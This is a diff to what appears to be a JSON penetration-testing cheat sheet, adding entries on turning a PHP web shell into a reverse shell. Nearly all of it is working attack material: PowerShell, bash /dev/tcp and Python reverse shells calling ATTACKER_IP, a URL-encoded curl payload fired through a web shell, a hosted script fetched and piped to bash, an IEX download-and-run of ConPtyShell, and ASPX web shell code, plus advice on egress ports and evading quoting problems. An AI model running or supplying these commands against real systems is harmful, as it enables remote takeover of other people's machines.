@@ -7259,6 +7259,10 @@
    {
     "id": "v8-web-burp",
     "label": "edit the request in Burp (see Burp task)"
+   },
+   {
+    "id": "v3-ref-2",
+    "label": "turn the ?cmd= web shell into a reverse shell"
    }
   ]
  },
@@ -22597,6 +22601,10 @@
    {
     "cmd": "powershell -nop -c \"$c=New-Object Net.Sockets.TCPClient('ATTACKER_IP',443);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$s.Write(([text.encoding]::ASCII.GetBytes($r)),0,$r.Length)}\"",
     "explanation": "Runs on a Windows target. The standard PowerShell callback; base64-encode it if quoting mangles it on the way in"
+   },
+   {
+    "cmd": "curl \"http://$IP/shell.php?cmd=$(python3 -c 'import urllib.parse;print(urllib.parse.quote(\"bash -c \\\"bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1\\\"\"))')\"",
+    "explanation": "Runs on KALI, with nc -lvnp 443 already up. Turns a ?cmd= web shell (proof of RCE, not a shell) into a reverse shell - python does the URL encoding so you are not fighting it by hand. The bash -c wrapper matters: PHP system() runs under sh, and /dev/tcp only exists in bash"
    }
   ],
   "links": [
@@ -22641,8 +22649,16 @@
   "objective": "Get a callback from code execution on a target, using an interpreter that is actually present on it.",
   "env": "either",
   "expected": "On Kali the listener prints a connection from the target's address; on a Linux callback you get a shell prompt or, with the mkfifo and nc variants, no prompt at all but working commands. A Windows PowerShell callback typically gives you no prompt either — type whoami to confirm before assuming it failed.",
-  "interpretation": "The listener goes up on Kali first, every time — the most common reason a payload \"does not work\" is that nothing was listening when it fired. Choose the port for egress rather than habit: 443 and 80 leave restrictive networks when 4444 does not. Then choose the language by what is on the target, not by preference, and remember that the bash /dev/tcp form needs bash specifically and a context that actually runs a shell. Quoting is the other half of the problem: these one-liners are full of characters that a web parameter, a cmd.exe wrapper or a log-injection path will mangle, and a mangled payload fails the same way a blocked one does, so when a one-liner dies instantly, suspect the delivery before the technique. A raw callback is also fragile — no job control, no tab completion, and Ctrl+C kills it — so the first thing to do with a new Linux shell is upgrade it, and on Windows prefer the ConPtyShell pair if you can host the script.",
+  "interpretation": "The listener goes up on Kali first, every time — the most common reason a payload \"does not work\" is that nothing was listening when it fired. Choose the port for egress rather than habit: 443 and 80 leave restrictive networks when 4444 does not. Then choose the language by what is on the target, not by preference, and remember that the bash /dev/tcp form needs bash specifically and a context that actually runs a shell. Quoting is the other half of the problem: these one-liners are full of characters that a web parameter, a cmd.exe wrapper or a log-injection path will mangle, and a mangled payload fails the same way a blocked one does, so when a one-liner dies instantly, suspect the delivery before the technique. A raw callback is also fragile — no job control, no tab completion, and Ctrl+C kills it — so the first thing to do with a new Linux shell is upgrade it, and on Windows prefer the ConPtyShell pair if you can host the script. From a web shell specifically: if nothing lands, it is egress first (try 80), then quoting, then payload type - change one thing at a time, and upgrade the shell the moment it arrives.",
   "alternatives": [
+   {
+    "cmd": "echo 'bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1' > ~/evil/s.sh && cd ~/evil && sudo python3 -m http.server 80",
+    "explanation": "Runs on KALI. The no-encoding route from a web shell: host a one-line script, then make the target fetch and pipe it (next line)"
+   },
+   {
+    "cmd": "curl \"http://$IP/shell.php?cmd=curl+ATTACKER_IP/s.sh|bash\"",
+    "explanation": "Runs on KALI. Fires the hosted script through the web shell - nothing in the payload needs URL encoding. Swap curl for wget -qO- if the box has no curl"
+   },
    {
     "cmd": "python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"ATTACKER_IP\",443));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])'",
     "explanation": "Runs on a Linux target. Python, present on most Linux boxes"
@@ -22677,6 +22693,16 @@
     "cmd": "powershell -c \"IEX(New-Object System.Net.WebClient).DownloadString('http://ATTACKER_IP/Invoke-ConPtyShell.ps1');Invoke-ConPtyShell -RemoteIp ATTACKER_IP -RemotePort 4444 -Rows 40 -Cols 120\"",
     "explanation": "Runs on a Windows target. ConPtyShell, which gives a genuinely interactive Windows shell with tab completion. Pair it with the stty listener above",
     "note": "Only works paired with the stty raw listener. Catching it with a plain nc gives you a garbled terminal."
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-ref-3a",
+    "label": "upgrade the shell once it lands"
+   },
+   {
+    "id": "v3-sa-19",
+    "label": "getting the web shell there (File upload attacks)"
    }
   ]
  },
@@ -22747,6 +22773,12 @@
    {
     "cmd": "<%@ Page Language=\"C#\" %><%System.Diagnostics.Process.Start(new System.Diagnostics.ProcessStartInfo(\"cmd.exe\",\"/c \"+Request[\"c\"]){UseShellExecute=false,RedirectStandardOutput=true}).StandardOutput.ReadToEnd()%>",
     "explanation": "ASPX webshell content, for a current IIS"
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-ref-2",
+    "label": "web shell to reverse shell (encoded curl or hosted script)"
    }
   ]
  },
